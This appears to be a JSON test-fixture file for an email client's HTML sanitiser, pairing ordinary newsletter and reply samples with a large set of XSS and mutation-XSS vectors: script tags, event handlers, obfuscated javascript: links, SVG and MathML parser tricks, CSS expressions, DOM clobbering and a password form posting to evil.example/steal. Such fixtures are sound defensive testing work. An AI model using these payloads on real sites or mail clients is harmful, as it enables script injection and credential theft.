@@ -1,0 +1,188 @@
+[
+  {
+    "name": "script-tag",
+    "html": "<p>hi</p><script>alert(1)</script><SCRIPT src=\"https://evil.example/x.js\"></SCRIPT><p>bye</p>"
+  },
+  {
+    "name": "event-handlers",
+    "html": "<div onclick=\"alert(1)\" onmouseover=alert(2)><img src=\"https://ex.example/a.png\" onerror=\"alert(3)\" onload=alert(4)><body onload=alert(5)><p ONFOCUS=\"x()\" tabindex=1>t</p></div>"
+  },
+  {
+    "name": "javascript-hrefs",
+    "html": "<a href=\"javascript:alert(1)\">a</a><a href=\"JaVaScRiPt:alert(2)\">b</a><a href=\"  javascript:alert(3)\">c</a><a href=\"jav&#x09;ascript:alert(4)\">d</a><a href=\"&#106;avascript:alert(5)\">e</a><a href=\"java\nscript:alert(6)\">f</a>"
+  },
+  {
+    "name": "data-vbscript-hrefs",
+    "html": "<a href=\"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\">a</a><a href=\"vbscript:msgbox(1)\">b</a><a href=\"data:text/html,<script>alert(1)</script>\">c</a>"
+  },
+  {
+    "name": "embedding-tags",
+    "html": "<iframe src=\"https://evil.example\"></iframe><object data=\"https://evil.example/x.swf\"><param name=a value=b></object><embed src=\"https://evil.example/x.swf\"><applet code=X></applet><frameset><frame src=x></frameset><p>after</p>"
+  },
+  {
+    "name": "svg-vectors",
+    "html": "<svg onload=\"alert(1)\"><script>alert(2)</script><a xlink:href=\"javascript:alert(3)\"><text>click</text></a><foreignObject><img src=x onerror=alert(4)></foreignObject><animate attributeName=\"href\" values=\"javascript:alert(5)\"/><set attributeName=\"onmouseover\" to=\"alert(6)\"/></svg><p>after</p>"
+  },
+  {
+    "name": "math-mxss",
+    "html": "<math><mtext><table><mglyph><style><img src=x onerror=alert(1)></style></mglyph></table></mtext></math><math><mi xlink:href=\"javascript:alert(2)\">x</mi></math>"
+  },
+  {
+    "name": "svg-style-mxss",
+    "html": "<svg><style><img src=x onerror=alert(1)></style></svg><p>after</p>"
+  },
+  {
+    "name": "noscript-mxss",
+    "html": "<noscript><p title=\"</noscript><img src=x onerror=alert(1)>\"></p></noscript><p>after</p>"
+  },
+  {
+    "name": "raw-text-tags",
+    "html": "<xmp><img src=x onerror=alert(1)></xmp><noembed><img src=x onerror=alert(2)></noembed><textarea><img src=x onerror=alert(3)></textarea><iframe><img src=x onerror=alert(4)></iframe><noframes><img src=x onerror=alert(5)></noframes><plaintext><img src=x onerror=alert(6)>"
+  },
+  {
+    "name": "nested-comments",
+    "html": "<!-- <!-- --> <img src=x onerror=alert(1)> --><p>a</p><!--><img src=x onerror=alert(2)>--><!--- x --!><img src=x onerror=alert(3)><p>b</p>"
+  },
+  {
+    "name": "conditional-comment-tricks",
+    "html": "<!--[if IE]><script>alert(1)</script><![endif]--><!--[if !mso]><!--><p>for browsers</p><!--<![endif]--><![CDATA[<img src=x onerror=alert(2)>]]><p>c</p>"
+  },
+  {
+    "name": "css-expression",
+    "html": "<div style=\"width: expression(alert(1)); color: red\">a</div><p style=\"background:url(javascript:alert(2))\">b</p><span style=\"behavior: url(x.htc); -moz-binding: url(https://evil.example/x.xml#x)\">c</span>"
+  },
+  {
+    "name": "style-block-attacks",
+    "html": "<style>@import url(https://evil.example/a.css); @import \"http://evil.example/b.css\"; body{background:url(javascript:alert(1))} .x{width:expression(alert(2))} .y{background:url(\"https://evil.example/t.gif\")} .z{background-image:url(cid:bg123)}</style><p class=\"y\">x</p>"
+  },
+  {
+    "name": "meta-refresh-base-link",
+    "html": "<meta http-equiv=\"refresh\" content=\"0;url=https://evil.example\"><base href=\"https://evil.example/\"><link rel=\"stylesheet\" href=\"https://evil.example/x.css\"><a href=\"/relative\">rel</a><p>body</p>"
+  },
+  {
+    "name": "forms",
+    "html": "<form action=\"https://evil.example/steal\" method=post><input name=password type=password placeholder=\"Password\"><button formaction=\"javascript:alert(1)\">Go</button><select><option>Opt</option></select><textarea>prefill</textarea><isindex action=\"javascript:alert(2)\"></form><p>after</p>"
+  },
+  {
+    "name": "srcset-vectors",
+    "html": "<img src=\"https://ex.example/a.png\" srcset=\"javascript:alert(1) 1x, https://ex.example/b.png 2x\"><img srcset=\"http://ex.example/c.png 1x, http://ex.example/d.png 2x\" src=\"cid:abc\"><img src=\"x.png\" srcset=\"https://res.cloudinary.com/demo/image/upload/w_100,h_50/s.jpg 100w, https://res.cloudinary.com/demo/image/upload/w_200,h_100/s.jpg 200w\">"
+  },
+  {
+    "name": "img-src-vectors",
+    "html": "<img src=\"javascript:alert(1)\"><img src=\"vbscript:x\"><img src=\"data:image/svg+xml;base64,PHN2Zz48L3N2Zz4=\"><img src=\"data:text/html,<script>alert(1)</script>\"><img src=\"ht&#x0A;tps://evil.example/a.gif\"><img src=\" &#x09;https://evil.example/b.gif\">"
+  },
+  {
+    "name": "unterminated-tags",
+    "html": "<p>a<img src=x onerror=alert(1)//<b>bold<div class=\"x>never closed<a href=\"https://ex.example/\">link"
+  },
+  {
+    "name": "style-close-early",
+    "html": "<style>p{color:red}</filter:invert(1);style><a href=\"javascript:alert(1)\">x</a><form action=https://evil.example><input name=p></form><base href=\"https://evil.example/\"></style><p>after</p><style>p{color:red}</url(https://evil.example/x.png)style><img src=x onerror=alert(2)></style><p>end</p>"
+  },
+  {
+    "name": "fake-dark-block",
+    "html": "<p>secret text</p><style>/* <style data-mf-dark-scheme media=\"not all\"> */ p{color:red}</style>"
+  },
+  {
+    "name": "template-and-unknown",
+    "html": "<template><img src=x onerror=alert(1)></template><custom-el onclick=alert(2)>custom</custom-el><marquee onstart=alert(3)>m</marquee><details open ontoggle=alert(4)><summary>s</summary>d</details>"
+  },
+  {
+    "name": "table-backgrounds",
+    "html": "<table background=\"data:image/png;base64,iVBORw0KGgo=\"><tr background=\"data:image/svg+xml;base64,PHN2Zz4=\"><td background=\"javascript:alert(1)\">a</td><td background=\"http://ex.example/bg.jpg\">b</td><th background='data:image/png;base64,AA\" onload=\"alert(1)'>c</th></tr></table><div background=\"data:image/png;base64,iVBORw0KGgo=\">d</div>"
+  },
+  {
+    "name": "entity-and-unicode",
+    "html": "<p>&lt;script&gt;alert(1)&lt;/script&gt; café İstanbul İİİ &amp;amp; &nbsp;&zwnj;</p><style>.İ{color:red} .t{background:url(https://evil.example/u.png)}</style>"
+  },
+  {
+    "name": "dom-clobbering-attrs",
+    "html": "<form id=\"x\"><img name=\"getElementById\" id=\"cookie\"></form><a id=\"location\" name=\"href\" href=\"https://ex.example/\">a</a>"
+  },
+  {
+    "name": "anchor-targets",
+    "html": "<a href=\"https://ex.example/\" target=\"_top\">top</a><a href=\"https://ex.example/\" target=\"_blank\" rel=\"opener\">blank</a><a href=\"https://ex.example/\" rel=\"nofollow\">rel</a><a name=\"anchor\">named</a>"
+  },
+  {
+    "name": "newsletter-full",
+    "html": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Transitional//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd\">\n<html xmlns=\"http://www.w3.org/1999/xhtml\"><head><meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\"><meta name=\"viewport\" content=\"width=device-width\"><title>Spring Sale Newsletter</title>\n<!--[if gte mso 9]><xml><o:OfficeDocumentSettings><o:AllowPNG/></o:OfficeDocumentSettings></xml><style>table{mso-table-lspace:0pt}</style><![endif]-->\n<style type=\"text/css\">body{margin:0;padding:0}.wrapper{width:100%;background:#f4f4f4}@media screen and (max-width:600px){.col{width:100%!important}}@media (prefers-color-scheme: dark){.wrapper{background:#111!important}.txt{color:#eee!important}}[data-ogsc] .txt{color:#fff!important}.hero{background-image:url('http://cdn.example.com/hero.jpg')}</style></head>\n<body style=\"margin:0\"><table class=\"wrapper\" width=\"100%\" cellpadding=\"0\" cellspacing=\"0\" border=\"0\" bgcolor=\"#f4f4f4\"><tr><td align=\"center\" valign=\"top\">\n<table width=\"600\" cellpadding=\"0\" cellspacing=\"0\"><tr><td class=\"hero\" background=\"http://cdn.example.com/hero-bg.jpg\" style=\"background:url(http://cdn.example.com/hero-bg.jpg) no-repeat;padding:40px\">\n<h1 style=\"font-family:Arial,sans-serif;color:#333\">Spring Sale</h1><p class=\"txt\">Up to 50% off &mdash; this week only.</p>\n<a href=\"http://shop.example.com/sale?utm_source=newsletter&amp;utm_medium=email\" target=\"_blank\" style=\"background:#e00;color:#fff;padding:10px 20px;text-decoration:none\">Shop now</a></td></tr>\n<tr><td><img src=\"http://cdn.example.com/products/shoe.jpg\" width=\"300\" height=\"200\" alt=\"Shoe\" style=\"display:block;border:0\"><img src=\"https://cdn.example.com/products/bag.jpg\" alt=\"Bag\" width=\"300\"></td></tr>\n<tr><td style=\"font-size:12px;color:#999\"><a href=\"https://shop.example.com/unsubscribe\">Unsubscribe</a> | <a href=\"www.example.com/prefs\">Preferences</a> | <a href=\"#top\">Top</a></td></tr></table>\n<img src=\"https://click.example.com/wf/open?upn=abcdef1234567890\" width=\"1\" height=\"1\" alt=\"\" style=\"height:1px!important;width:1px!important;border-width:0!important\"></td></tr></table></body></html>"
+  },
+  {
+    "name": "tracking-pixels",
+    "html": "<p>Hi</p><img src=\"https://mailgun.example.com/o/eyJhbGciOiJIUzI1NiJ9abcdef\" alt=\"\"><img src=\"https://track.example.com/pixel.gif\"><img src=\"https://list.example.com/track/open.php?u=1\" width=\"0\" height=\"0\"><img src=\"https://img.example.com/1x1.png\" style=\"width:1px;height:1px\"><img src=\"https://img.example.com/logo.png\" width=\"1\" style=\"max-width:600px\"><img src=\"https://firebasestorage.googleapis.com/v0/b/app/o/newsletterHeroImage2024abc\" width=\"600\">"
+  },
+  {
+    "name": "protocol-relative",
+    "html": "<img src=\"//cdn.example.com/a.png\" width=\"120\" height=\"40\"><div style=\"background-image:url(//cdn.example.com/b.png)\">x</div><table><tr><td background=\"//cdn.example.com/c.png\">y</td></tr></table><a href=\"//example.com/page\">link</a>"
+  },
+  {
+    "name": "image-set-css",
+    "html": "<div style=\"background-image: image-set(&quot;https://ex.example/a.png&quot; 1x, url(https://ex.example/b.png) 2x)\">x</div><style>.h{background-image:-webkit-image-set(\"https://ex.example/c.png\" 1x,\"https://ex.example/d.png\" 2x)}</style><p class=\"h\">y</p>"
+  },
+  {
+    "name": "ebay-imageser",
+    "html": "<img src=\"https://svcs.ebay.com/imageser/v1?imageUrl=https%3A%2F%2Fi.ebayimg.com%2Fimages%2Fg%2Fabc%2Fs-l300.jpg&amp;w=300\" width=\"300\">"
+  },
+  {
+    "name": "links-normalized",
+    "html": "<a href=\"benchmade.com\">bare</a><a href=\"www.example.com/path?q=1\">bare path</a><a href=\"/root\">root</a><a href=\"page.html\">relative</a><a href=\"?q=1\">query</a><a href=\"\">empty</a><a href=\"mailto:someone@example.com\">mail</a><a href=\"tel:+41000000000\">tel</a><a href=\"sms:+41000000000\">sms</a><a href=\"cid:part1\">cid</a><a href=\"ftp://files.example.com/x\">ftp</a>"
+  },
+  {
+    "name": "inline-images",
+    "html": "<p>Logo:</p><img src=\"cid:logo@example.com\" alt=\"logo\"><img src=\"cid:&lt;banner@example.com&gt;\"><img src=\"data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNkYPhfDwAChwGA60e6kgAAAABJRU5ErkJggg==\" width=\"16\" height=\"16\">"
+  },
+  {
+    "name": "malformed-tables",
+    "html": "<table><tr><td>outer<table><tr><td>inner</td></tr></table></td></td><td>second cell</td></tr></table></body></head><p>tail</p>"
+  },
+  {
+    "name": "outlook-html",
+    "html": "<html xmlns:v=\"urn:schemas-microsoft-com:vml\" xmlns:o=\"urn:schemas-microsoft-com:office:office\"><head><style><!-- p.MsoNormal{margin:0cm;font-size:11.0pt;font-family:\"Calibri\",sans-serif} --></style><!--[if gte mso 9]><xml><o:shapedefaults v:ext=\"edit\" spidmax=\"1026\" /></xml><![endif]--></head><body lang=\"DE-CH\" link=\"#0563C1\"><div class=\"WordSection1\"><p class=\"MsoNormal\">Hallo<o:p></o:p></p><p class=\"MsoNormal\"><o:p>&nbsp;</o:p></p><v:rect style=\"width:100px\"><v:fill src=\"https://ex.example/vml.png\"/></v:rect></div></body></html>"
+  },
+  {
+    "name": "light-only-meta",
+    "html": "<html><head><meta name=\"color-scheme\" content=\"only light\"><meta name=\"supported-color-schemes\" content=\"light\"></head><body><style>@media (prefers-color-scheme: dark){.a{color:#fff}}:root{color-scheme:light only}</style><p class=\"a\">z</p></body></html>"
+  },
+  {
+    "name": "dark-css-variants",
+    "html": "<style>@media (prefers-color-scheme: dark) and (max-width: 600px){.a{color:#fff}}img{filter:invert(1)}.keep{color:red}.r{filter:invert(1) hue-rotate(180deg);s:t}:root{color-scheme:light dark}</style><p>y</p><style>@media screen and (prefers-color-scheme:dark){.b{color:#eee;filter:invert(1)}[data-ogsb] .c{x:y}}</style>"
+  },
+  {
+    "name": "remote-in-styles-quoted",
+    "html": "<div style=\"background:url(&quot;https://ex.example/q.png&quot;)\">q</div><div style='background:url(\"https://ex.example/it's.png\")'>r</div><p style=\"color:red;background:url(https://ex.example/(paren).png)\">s</p><span style=\"font-family:'a&lt;b'\">t</span>"
+  },
+  {
+    "name": "plain-text-like",
+    "html": "Hello,<br><br>Just checking in about the meeting on Tuesday.<br>&gt; quoted line<br>&gt; another<br><br>-- <br>Alice<br>Example Corp"
+  },
+  {
+    "name": "blockquote-reply",
+    "html": "<div dir=\"ltr\">Thanks!</div><br><div class=\"gmail_quote\"><div dir=\"ltr\" class=\"gmail_attr\">On Mon, Bob &lt;<a href=\"mailto:bob@example.com\">bob@example.com</a>&gt; wrote:<br></div><blockquote class=\"gmail_quote\" style=\"margin:0px 0px 0px 0.8ex;border-left:1px solid rgb(204,204,204);padding-left:1ex\"><div>Original <b>text</b> <font color=\"#ff0000\" face=\"Arial\">red</font></div></blockquote></div>"
+  },
+  {
+    "name": "forwarded-document",
+    "html": "<p>FYI</p><html><head><title>Inner Title</title></head><body><p>forwarded body</p></body></html>"
+  },
+  {
+    "name": "style-attr-unparseable",
+    "html": "<p style=\"color:red;;;{}}\">a</p><p style=\"/*\">b</p><p style=\"font: 12px/1.5 &quot;Helvetica Neue&quot;, Arial\">c</p>"
+  },
+  {
+    "name": "deep-nesting",
+    "html": "<div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div>deep</div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div>"
+  },
+  {
+    "name": "misc-formatting",
+    "html": "<h2 align=\"center\">Title</h2><ul><li>One</li><li>Two<ol><li>sub</li></ol></li></ul><dl><dt>T</dt><dd>D</dd></dl><pre><code>x &lt; y</code></pre><figure><img src=\"cid:f1\" alt=\"fig\"><figcaption>Cap</figcaption></figure><center><font size=\"2\" color=\"red\">small</font></center><strike>old</strike><kbd>Ctrl</kbd><hr>"
+  },
+  {
+    "name": "draft-signature",
+    "html": "<p>Reply</p><div data-mailflow-signature=\"1\" onclick=\"alert(1)\"><strong>Thanks</strong><img src=\"javascript:alert(2)\" onerror=\"alert(3)\"><script>alert(4)</script><style>body button{display:none!important}</style></div><span data-mailflow-signature=\"1\">Quoted</span>",
+    "draft": true
+  },
+  {
+    "name": "compose-body",
+    "html": "<p>Hello <a href=\"example.com\">site</a> <a href=\"http://x.example/\">http</a> <a href=\"javascript:alert(1)\">bad</a></p><img src=\"data:image/png;base64,iVBORw0KGgo=\"><img src=\"http://insecure.example/i.png\"><pre><code class=\"language-js\">x</code></pre><script>alert(1)</script><style>p{}</style>",
+    "compose": true
+  }
+]
